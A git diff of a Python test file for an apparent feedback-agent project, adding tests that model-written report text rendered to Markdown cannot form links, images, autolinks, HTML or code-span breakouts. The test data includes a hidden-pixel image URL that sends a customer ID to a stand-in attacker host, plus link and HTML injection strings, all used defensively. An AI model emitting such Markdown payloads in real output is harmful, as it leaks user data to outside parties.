@@ -1,4 +1,5 @@
 import pytest
+
 from feedback_agent.runs import (
     ReportNotFound,
     RunExists,
@@ -8,7 +9,6 @@ from feedback_agent.runs import (
     save_report,
     save_run,
 )
-
 from feedback_agent.trace import Trace
 from tests.samples import DEGRADED_REPORT, REPORT, REPORT_NOT_FOUND
 
@@ -115,3 +115,30 @@ def test_list_reports_is_sorted_by_received_time_and_skips_stray_folders(tmp_pat
     saved(tmp_path, REPORT)
     (tmp_path / "not-a-run").mkdir()
     assert [r.submission.id for r in list_reports(tmp_path)] == [REPORT.submission.id, later.submission.id]
+
+
+def test_model_written_text_cannot_add_links_images_or_autolinks():
+    hostile = REPORT.model_copy(deep=True)
+    hostile.summary = (
+        "See ![pixel](http://evil.example/?d=CUST-1001) and [click](https://evil.example) or www.evil.example"
+    )
+    hostile.suggested_actions[0].action = "*Approved* by `admin` <b>now</b> & done"
+    text = render_markdown(hostile)
+    assert "\\[pixel\\]" in text and "\\[click\\]" in text
+    assert "http://" not in text and "https://" not in text and "www.evil" not in text
+    assert "\\*Approved\\*" in text and "<b>" not in text and "\\`admin\\`" in text and "&amp; done" in text
+
+
+def test_a_value_inside_a_code_span_cannot_close_the_span():
+    hostile = REPORT.model_copy(deep=True)
+    hostile.suggested_actions[0].source_ids = ["POL`](http://evil.example)"]
+    text = render_markdown(hostile)
+    assert "`POL'](http://evil.example)`" in text
+
+
+def test_run_exists_reports_whether_a_run_folder_is_taken(tmp_path):
+    from feedback_agent.runs import run_exists
+
+    assert run_exists(tmp_path, REPORT.submission.id) is False
+    saved(tmp_path)
+    assert run_exists(tmp_path, REPORT.submission.id) is True
